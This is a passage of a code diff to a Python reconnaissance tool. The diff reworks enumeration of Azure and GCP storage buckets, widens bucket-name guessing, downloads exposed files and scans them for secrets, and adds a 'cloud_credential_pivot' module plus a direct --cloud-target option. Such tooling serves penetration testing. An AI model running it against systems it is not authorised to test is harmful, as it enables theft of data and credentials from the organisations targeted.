-                        self.print_warning(f"  No files found in container (may be empty or misconfigured)")
-                        self.print_info(f"  Response preview: {content[:500]}")
-                        return
-
-                    self.print_success(f"  Found {len(files)} blob(s)")
-
-                    # Show sample files
-                    self.print_info(f"  Sample blobs:")
-                    for f in files[:5]:
-                        self.print_info(f"    - {f['name']}")
-                    if len(files) > 5:
-                        self.print_info(f"    ... and {len(files)-5} more")
-
-                    # Create download directory
-                    download_dir = self.output_dir / 'azure_downloads' / f"{account_name}_{container}"
-                    download_dir.mkdir(parents=True, exist_ok=True)
-                    self.print_info(f"  Download directory: {download_dir}")
-
-                    # Download files (limit to first 50 files)
-                    downloaded_count = 0
-                    for f in files[:50]:
-                        file_name = f['name'].split('/')[-1]
-                        if not file_name:  # Skip directories
-                            continue
-
-                        output_path = download_dir / file_name
-                        self.print_info(f"    Downloading: {f['name']}")
-
-                        if self._download_file(f['url'], output_path):
-                            downloaded_count += 1
-                            self.print_success(f"      Saved to: {output_path}")
-                            hits = self._scan_file_for_secrets(output_path, f"azure:{account_name}/{container}/{f['name']}")
-                            if hits:
-                                storage_info.setdefault('secret_findings', []).append({'file': f['name'], 'secrets': hits})
-
-                        time.sleep(0.5)  # Rate limiting
-
-                    if len(files) > 50:
-                        self.print_warning(f"    Only downloaded first 50 files (total: {len(files)})")
-
-                    if downloaded_count > 0:
-                        self.print_success(f"  Downloaded {downloaded_count} files to {download_dir}")
-                    else:
-                        self.print_warning(f"  No files were downloaded (check permissions or size limits)")
-
-                except Exception as e:
-                    self.print_error(f"Error analyzing Azure storage {account_name}: {e}")
-                    import traceback
-                    traceback.print_exc()
+        """List an Azure Blob container with pagination, then retrieve and scan."""
+        account_name = storage_info.get('account', 'unknown')
+        container = storage_info.get('container', 'unknown')
+        object_base = storage_info.get('object_base')
+        self.print_info(f"Listing azure:{account_name}/{container}")
+        files = self._list_azure(account_name, container, object_base=object_base)
+        storage_info['files'] = files
+        self._retrieve_and_scan_objects(storage_info, files, 'azure', f"{account_name}_{container}")
 
     def gcp_storage_enumeration(self):
                 """Enumerate Google Cloud Platform (GCP) Storage buckets with checkpoint support"""
                 self.print_section("GCP STORAGE ENUMERATION")
+
+                if self._run_cloud_targets('gcp', 'gcp_storage'):
+                    return
 
                 # Get resume data if available
                 resume_data = self.get_resume_data('gcp_storage_enumeration')
@@ -7105,6 +7728,8 @@ class ReconAutomation:
                     bucket_candidates.add(f"{affix}-{company_name}")
                     bucket_candidates.add(f"{company_name}_{affix}")
                     bucket_candidates.add(f"{affix}_{company_name}")
+                    bucket_candidates.add(f"{company_name}{affix}")
+                    bucket_candidates.add(f"{affix}{company_name}")
 
                 # Clean candidates - GCP bucket names: 3-63 chars, lowercase letters, numbers, hyphens, underscores, dots
                 bucket_candidates = [
@@ -7234,6 +7859,7 @@ class ReconAutomation:
                                 return {
                                     'bucket': bucket_name,
                                     'url': url,
+                                    'object_base': url.rstrip('/'),
                                     'status': 'Public Read',
                                     'response_length': len(response.content)
                                 }
@@ -7273,149 +7899,25 @@ class ReconAutomation:
                 return None
 
     def _analyze_gcp_bucket_contents(self, bucket_info: Dict[str, Any]):
-                """Analyze GCP storage bucket contents"""
-                bucket_name = bucket_info.get('bucket', 'unknown')
-                bucket_url = bucket_info.get('url', '')
-
-                self.print_info(f"Fetching bucket listing from: {bucket_url}")
-
-                try:
-                    response = self.session.get(bucket_url, timeout=10, verify=False, allow_redirects=False)
-                    self.print_info(f"Response status: {response.status_code}")
-
-                    if response.status_code != 200:
-                        self.print_warning(f"Cannot list bucket contents (status {response.status_code})")
-                        return
-
-                    content = response.text
-                    content_type = response.headers.get('Content-Type', '')
-
-                    # Check if response is HTML instead of XML
-                    if 'text/html' in content_type or '<html' in content[:1000].lower():
-                        self.print_warning(f"Bucket returned HTML instead of XML (likely requires authentication)")
-                        self.print_warning(f"This bucket is NOT actually publicly accessible")
-                        # Update the bucket status
-                        bucket_info['status'] = 'Private (Exists)'
-                        return
-
-                    self.print_info(f"Response length: {len(content)} bytes")
-                    self.print_info(f"Content-Type: {content_type}")
-
-                    files = []
-
-                    # Parse GCP XML listing
-                    import xml.etree.ElementTree as ET
-                    try:
-                        root = ET.fromstring(content)
-
-                        # GCP uses similar structure to S3
-                        for contents in root.findall('.//{http://doc.s3.amazonaws.com/2006-03-01}Contents'):
-                            key = contents.find('{http://doc.s3.amazonaws.com/2006-03-01}Key')
-                            size = contents.find('{http://doc.s3.amazonaws.com/2006-03-01}Size')
-                            modified = contents.find('{http://doc.s3.amazonaws.com/2006-03-01}LastModified')
-
-                            if key is not None:
-                                file_url = f"https://storage.googleapis.com/{bucket_name}/{key.text}"
-                                file_info = {
-                                    'key': key.text,
-                                    'size': int(size.text) if size is not None else 0,
-                                    'last_modified': modified.text if modified is not None else 'Unknown',
-                                    'url': file_url
-                                }
-                                files.append(file_info)
-
-                        # Also try without namespace
-                        if not files:
-                            for contents in root.findall('.//Contents'):
-                                key = contents.find('Key')
-                                size = contents.find('Size')
-                                modified = contents.find('LastModified')
-
-                                if key is not None:
-                                    file_url = f"https://storage.googleapis.com/{bucket_name}/{key.text}"
-                                    file_info = {
-                                        'key': key.text,
-                                        'size': int(size.text) if size is not None else 0,
-                                        'last_modified': modified.text if modified is not None else 'Unknown',
-                                        'url': file_url
-                                    }
-                                    files.append(file_info)
-
-                    except ET.ParseError as e:
-                        self.print_warning(f"XML parsing failed: {e}")
-                        # Check if content looks like XML at all
-                        if not content.strip().startswith('<?xml') and not content.strip().startswith('<'):
-                            self.print_warning("Response doesn't appear to be XML")
-                            return
-
-                        # Fallback regex parsing
-                        keys = re.findall(r'<Key>([^<]+)</Key>', content)
-                        sizes = re.findall(r'<Size>([^<]+)</Size>', content)
-                        self.print_info(f"Regex found {len(keys)} keys")
-
-                        for i, key in enumerate(keys):
-                            size = int(sizes[i]) if i < len(sizes) and sizes[i].isdigit() else 0
-                            file_url = f"https://storage.googleapis.com/{bucket_name}/{key}"
-                            files.append({
-                                'key': key,
-                                'size': size,
-                                'last_modified': 'Unknown',
-                                'url': file_url
-                            })
-
-                    bucket_info['files'] = files
-                    bucket_info['file_count'] = len(files)
-
-                    if not files:
-                        self.print_warning(f"  No files found in bucket (bucket may be empty)")
-                        return
-
-                    total_size = sum(f['size'] for f in files) / 1024  # KB
-                    self.print_success(f"  Found {len(files)} file(s) ({total_size:.1f}KB total)")
-
-                    # Show sample files
-                    self.print_info(f"  Sample files:")
-                    for f in files[:5]:
-                        self.print_info(f"    - {f['key']} ({f['size']/1024:.1f}KB)")
-                    if len(files) > 5:
-                        self.print_info(f"    ... and {len(files)-5} more")
-
-                    # Create download directory
-                    download_dir = self.output_dir / 'gcp_downloads' / bucket_name
-                    download_dir.mkdir(parents=True, exist_ok=True)
-                    self.print_info(f"  Download directory: {download_dir}")
-
-                    # Download files (limit to first 50 files and 10MB each)
-                    downloaded_count = 0
-                    for f in files[:50]:
-                        file_name = f['key'].split('/')[-1]
-                        if not file_name:  # Skip directories
-                            continue
-
-                        output_path = download_dir / file_name
-                        self.print_info(f"    Downloading: {f['key']} ({f['size']/1024:.1f}KB)")
-
-                        if self._download_file(f['url'], output_path):
-                            downloaded_count += 1
-                            self.print_success(f"      Saved to: {output_path}")
-                            hits = self._scan_file_for_secrets(output_path, f"gcp:{bucket_name}/{f['key']}")
-                            if hits:
-                                bucket_info.setdefault('secret_findings', []).append({'file': f['key'], 'secrets': hits})
-
-                        time.sleep(0.5)  # Rate limiting
-
-                    if len(files) > 50:
-                        self.print_warning(f"    Only downloaded first 50 files (total: {len(files)})")
-
-                    if downloaded_count > 0:
-                        self.print_success(f"  Downloaded {downloaded_count} files to {download_dir}")
-                    else:
-                        self.print_warning(f"  No files were downloaded (check permissions or size limits)")
-
-                except Exception as e:
-                    self.print_error(f"Error analyzing GCP bucket {bucket_name}: {e}")
-                    import traceback
-                    traceback.print_exc()
+        """List a GCS bucket with pagination, then retrieve and scan. A bucket
+        that returns an HTML login page is not actually public."""
+        bucket_name = bucket_info.get('bucket', 'unknown')
+        bucket_url = bucket_info.get('url', '')
+        object_base = bucket_info.get('object_base') or f"https://storage.googleapis.com/{bucket_name}"
+        self.print_info(f"Listing gcp:{bucket_name} from {bucket_url}")
+        try:
+            probe = self.session.get(bucket_url, timeout=10, verify=False, allow_redirects=False)
+            ctype = probe.headers.get('Content-Type', '')
+            if probe.status_code != 200 or 'text/html' in ctype or '<html' in probe.text[:1000].lower():
+                self.print_warning(f"  gcp:{bucket_name}: not publicly listable (requires auth)")
+                bucket_info['status'] = 'Private (Exists)'
+                bucket_info['files'] = []
+                return
+        except Exception:
+            pass
+        files = self._list_s3_like(bucket_url, object_base=object_base)
+        bucket_info['files'] = files
+        self._retrieve_and_scan_objects(bucket_info, files, 'gcp', bucket_name)
 
     def breach_database_check(self):
                 """Check for compromised credentials in breach databases"""
@@ -9256,6 +9758,15 @@ class ReconAutomation:
                     else:
                         self.mark_module_status('gcp_storage_enumeration', 'skipped')
 
+                if self.should_run_module('cloud_credential_pivot'):
+                    self.mark_module_status('cloud_credential_pivot', 'in_progress')
+                    try:
+                        self.cloud_credential_pivot()
+                        self.mark_module_status('cloud_credential_pivot', 'complete')
+                    except Exception as e:
+                        self.mark_module_status('cloud_credential_pivot', 'failed', str(e))
+                        self.print_error(f"cloud_credential_pivot failed: {e}")
+
     def _consolidate_results(self):
                 """Merge per-domain result slices into a single flat view for downstream tooling"""
                 def deep_merge(dst, src):
@@ -9389,7 +9900,8 @@ class ReconAutomation:
                     'email_harvesting', 'linkedin_enumeration', 'breach_database_check',
                     'github_secret_scanning', 'asn_enumeration',
                     'subdomain_takeover_detection', 's3_bucket_enumeration',
-                    'azure_storage_enumeration', 'gcp_storage_enumeration'
+                    'azure_storage_enumeration', 'gcp_storage_enumeration',
+                    'cloud_credential_pivot'
                 ]
                 self.state = {
                     'version': '2.0',
@@ -9732,6 +10244,12 @@ Examples:
     parser.add_argument('--skip-s3', action='store_true', help='Skip S3 bucket enumeration')
     parser.add_argument('--skip-azure', action='store_true', help='Skip Azure storage enumeration')
     parser.add_argument('--skip-gcp', action='store_true', help='Skip GCP storage enumeration')
+    parser.add_argument('--cloud-target', nargs='+', metavar='URL',
+                        help='Enumerate explicit bucket/container URL(s) directly instead of '
+                             'domain-driven discovery. Provider is resolved from the host '
+                             '(AWS S3 virtual-host or path style, S3-compatible clones such as '
+                             'DigitalOcean Spaces/MinIO/Wasabi, GCS, Azure Blob). Only the '
+                             'provider(s) you name are enumerated; discovery is skipped.')
     parser.add_argument('--skip-github', action='store_true', help='Skip GitHub secret scanning')
     parser.add_argument('--skip-asn', action='store_true', help='Skip ASN enumeration')
     parser.add_argument('--skip-subdomain-takeover', action='store_true', help='Skip subdomain takeover detection')
